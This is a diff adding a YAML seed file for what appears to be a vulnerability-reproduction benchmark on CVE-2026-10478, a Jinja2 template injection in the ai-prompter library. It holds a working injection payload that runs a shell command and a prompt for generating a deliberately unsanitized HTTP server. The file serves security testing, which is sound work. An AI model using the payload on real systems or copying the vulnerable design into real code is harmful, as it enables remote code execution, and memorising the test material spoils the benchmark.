@@ -1,0 +1,108 @@
+# FAITHFUL 1=2 seed (branch jkhelif/faithful-1eq2), authored 2026-07-04.
+# CVE-2026-10478 (ai-prompter): Prompter renders inline template text through a
+# NON-sandboxed jinja2 Environment, so attacker-controlled template text is
+# server-side template injection -> RCE (CWE-94). Confirmed by inspecting the
+# installed package (ai-prompter==0.3.2):
+#   ai_prompter/__init__.py  Environment(loader=FileSystemLoader(...))  # non-sandboxed
+#   Prompter.render(self, data=None) -> renders template_text via jinja2
+# IMPORTANT (confirmed by inspection): the INLINE template arg is `template_text`,
+# NOT `template`/`prompt_template` (the latter is treated as a template FILE name
+# and raises TemplateNotFound). Exploit VERIFIED as-shipped:
+#   Prompter(template_text="{{ cycler.__init__.__globals__.os.popen('touch /tmp/vexds_pwned').read() }}").render()
+# creates the canary.
+# c.loc = the PUBLIC ai-prompter API Prompter.render; the buried sink is jinja2's
+# render.
+#
+# V_spec NOTE: Prompter.render is an instance method. The CURRENT installed
+# _all_location_calls (faithful-verifiers addition) MATCHES the natural form
+# `Prompter(template_text=body).render()` (receiver resolves to the class Head via
+# the Head(...).attr rule). Verified empirically. No V_spec gap.
+seed_id: ai-prompter-cve-2026-10478
+language: python
+category: taint_style
+library:
+  purl: "pkg:pypi/ai-prompter"
+  version: "0.3.2"
+  python_version: "3.11"
+cve:
+  id: CVE-2026-10478
+  cwe: ["CWE-94"]
+  advisory_uri: "https://nvd.nist.gov/vuln/detail/CVE-2026-10478"
+  location:
+    module: ai_prompter
+    symbol: Prompter.render
+    # After `from ai_prompter import Prompter`.
+    fq_call: "Prompter.render"
+    safe_alternatives:
+      - jinja2.sandbox.SandboxedEnvironment
+  exploit:
+    kind: server_side_template_injection
+    expected_effect: arbitrary_code_execution
+    canonical_payload: |
+      {{ cycler.__init__.__globals__.os.popen('touch /tmp/vexds_pwned').read() }}
+synth:
+  prompt_template: |
+    Write a single-file Python 3.11 HTTP server (app.py) that is a CONSUMER of
+    the ai-prompter library and reproduces CVE-2026-10478 by DRIVING the library's
+    real, NON-sandboxed template renderer. Do NOT re-implement jinja2.
+
+    EXACT LIBRARY CALL (this exact form is the render; do nothing else for it):
+      from ai_prompter import Prompter
+      rendered = Prompter(template_text=body).render()
+    - `Prompter(template_text=body).render()` is SYNCHRONOUS. `.render()` is a
+      METHOD: call it WITH parentheses; it RETURNS the rendered string directly.
+      Do NOT await it. Do NOT use asyncio or any event loop.
+    - You MUST pass the body via the `template_text=` KEYWORD (an INLINE template).
+      Do NOT use `prompt_template=` — ai-prompter treats that as a template FILE
+      name and raises TemplateNotFound. Do NOT pass both.
+    - Call `.render()` with NO arguments (no data is needed).
+    - `body` is the raw, unsanitized HTTP request body (attacker-controlled
+      template text). ai-prompter compiles it with `env.from_string(body)` and
+      renders it through its non-sandboxed jinja2 Environment inside `.render()`,
+      so a `{{ ... }}` expression EXECUTES.
+
+    Requirements:
+      - Expose HTTP POST /render using Python's built-in http.server. In do_POST,
+        read the raw request body and pass it UNMODIFIED to
+        `Prompter(template_text=body).render()`. No sanitization or validation.
+      - You MUST NOT import jinja2, and MUST NOT construct or execute any
+        Template/Environment yourself in app.py; the render happens INSIDE
+        ai-prompter.
+      - Do NOT write /tmp/vexds_pwned yourself; the file must be created ONLY as a
+        side-effect of the SSTI rendering through ai-prompter.
+
+    PoC body (emit EXACTLY this canonical SSTI pattern as poc_body; it creates
+    /tmp/vexds_pwned when rendered):
+      {{ cycler.__init__.__globals__.os.popen('touch /tmp/vexds_pwned').read() }}
+  expected_entrypoint: "python app.py"
+  expected_port: 8236
+  poc:
+    method: POST
+    path: /render
+    content_type: text/plain
+verification:
+  v_dyn:
+    location_filename_substring: "app.py"
+    location_function_name: "do_POST"
+    side_effect_path: "/tmp/vexds_pwned"
+    timeout_seconds: 10
+    witness: filesystem
+    library_reach_file: "ai_prompter"
+    library_reach_function: "render"
+    require_library_reach: true
+  v_stat:
+    engine: semgrep
+    bandit_rule: B701
+  v_spec:
+    # Matched: Prompter(template_text=body).render() resolves via Head(...).attr.
+    affected_must_contain_call_to: "Prompter.render"
+mutations:
+  - id: vcnp_remove_render
+    target_justification: vulnerable_code_not_present
+    description: "Rewrite the render to use a jinja2.sandbox.SandboxedEnvironment (or drop the render of attacker text). Postcondition: no Prompter.render of attacker text remains in the AST."
+  - id: vcniep_dead_guard
+    target_justification: vulnerable_code_not_in_execute_path
+    description: "Wrap every statement containing Prompter.render in `if False:`."
+  - id: vccnbca_constant_arg
+    target_justification: vulnerable_code_cannot_be_controlled_by_adversary
+    description: "Replace the template_text argument passed to Prompter(...) with the string literal 'const'. Postcondition: every location call takes only constant arguments."
